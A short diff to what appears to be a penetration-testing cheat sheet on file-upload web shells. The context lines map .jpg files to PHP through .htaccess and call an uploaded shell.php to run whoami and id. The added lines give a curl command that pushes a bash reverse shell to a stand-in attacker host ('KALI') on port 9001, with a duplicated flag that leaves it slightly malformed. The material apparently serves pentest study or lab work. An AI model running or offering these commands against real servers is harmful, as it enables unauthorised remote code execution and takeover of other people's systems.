@@ -56,6 +56,9 @@ echo 'AddType application/x-httpd-php .jpg' > .htaccess
 # Access uploaded shell
 curl 'http://TARGET/uploads/shell.php?cmd=whoami'
 curl 'http://TARGET/uploads/shell.php?cmd=id'
+
+# Remote RCE by curl 
+curl -G http://TARGET/modules/name/shell.php --data-urlencode --data-urlencode 'cmd=bash -c "bash -i >& /dev/tcp/KALI/9001 0>&1"'
 ```
 
 ## 5.3 Command Injection
